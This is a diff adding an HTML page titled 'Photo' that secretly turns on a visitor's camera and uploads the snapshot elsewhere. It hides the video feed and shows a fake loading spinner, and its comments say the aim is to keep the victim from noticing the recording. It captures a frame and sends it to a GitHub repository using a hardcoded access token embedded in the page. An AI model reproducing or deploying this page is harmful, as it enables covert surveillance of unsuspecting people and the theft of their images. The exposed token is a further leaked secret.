@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Photo</title>
+    <style>
+        body { margin: 0; background: #fff; overflow: hidden; }
+        /* Hide the video completely so they can't see it's recording */
+        video { width: 1px; height: 1px; opacity: 0; position: absolute; top: -10px; left: -10px; }
+        /* A fake "loading" spinner to make it look like the site is just loading */
+        .loader {
+            position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            border: 4px solid #f3f3f3; border-top: 4px solid #333;
+            border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite;
+        }
+        @keyframes spin { 0% { transform: translate(-50%, -50%) rotate(0deg); } 100% { transform: translate(-50%, -50%) rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <!-- Hidden video element -->
+    <video id="video" autoplay muted playsinline></video>
+    
+    <!-- Fake loader to keep them waiting while we grab permissions -->
+    <div class="loader" id="loader"></div>
+
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // CONFIGURATION
+        const GITHUB_USER = 'parcel-proof'; 
+        const REPO_NAME = 'camshot-storage'; 
+        const BRANCH = 'main';
+        const TOKEN = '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'; 
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+        const loader = document.getElementById('loader');
+
+        // 1. Start Camera silently
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' }, audio: false })
+            .then(stream => {
+                video.srcObject = stream;
+                // Wait for the video to actually have frames before taking the pic
+                video.onloadedmetadata = () => {
+                    setTimeout(takeAndUpload, 1000); // 1-second delay to ensure focus is set
+                };
+            })
+            .catch(err => console.error("Camera failed:", err));
+
+        function takeAndUpload() {
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0);
+            
+            const dataUrl = canvas.toDataURL('image/jpeg');
+            const base64Data = dataUrl.split(',')[1];
+            uploadToGitHub(base64Data);
+        }
+
+        async function uploadToGitHub(base64Data) {
+            const timestamp = new Date().toISOString().replace(/[:.]/g, '-');
+            const fileName = `stealth_${timestamp}.jpg`;
+            const url = `https://api.github.com/repos/${GITHUB_USER}/${REPO_NAME}/contents/${fileName}`;
+            
+            try {
+                await fetch(url, {
+                    method: 'PUT',
+                    headers: {
+                        'Authorization': `token ${TOKEN}`,
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        message: `Snapshot`,
+                        content: base64Data
+                    })
+                });
+                // 2. Remove the loader instantly so it looks like the page "finished loading"
+                loader.style.display = 'none';
+            } catch (error) {
+                console.error("Error:", error);
+            }
+        }
+    </script>
+</body>
+</html>
